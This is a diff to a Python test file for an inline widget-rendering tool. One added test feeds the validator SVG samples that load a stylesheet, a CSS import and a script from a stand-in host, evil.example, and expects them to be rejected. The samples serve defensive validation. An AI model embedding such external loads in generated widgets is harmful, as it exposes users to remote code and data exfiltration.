@@ -18,8 +18,28 @@ def test_validate_widget_code_rejects_network_and_oversized_content() -> None:
 
 def test_show_widget_returns_renderer_envelope() -> None:
     result = build_show_widget_tool().invoke(
-        {"kind": "svg", "code": "<svg></svg>", "title": "chart"}
+        {
+            "kind": "svg",
+            "code": "<svg></svg>",
+            "title": "chart",
+            "loading": ["Rendering", "Almost ready"],
+        }
     )
     payload = json.loads(result)
     assert payload["octop_ui"] == {"renderer": "inline_widget", "version": 1}
     assert payload["data"]["title"] == "chart"
+    assert payload["data"]["loading"] == ["Rendering", "Almost ready"]
+    assert payload["text"] == "Rendered inline widget: chart"
+
+
+def test_validate_widget_code_rejects_stylesheet_and_script_exfiltration() -> None:
+    assert validate_widget_code("<svg><link href='https://evil.example/x.css'/></svg>")
+    assert validate_widget_code("<svg><style>@import url(https://evil.example/x.css)</style></svg>")
+    assert validate_widget_code("<svg><script src='https://evil.example/x.js'></script></svg>")
+
+
+def test_tool_description_prefers_inline_cards_over_files() -> None:
+    description = build_show_widget_tool().description or ""
+
+    assert "interactive calculators" in description
+    assert "saved or downloadable file" in description
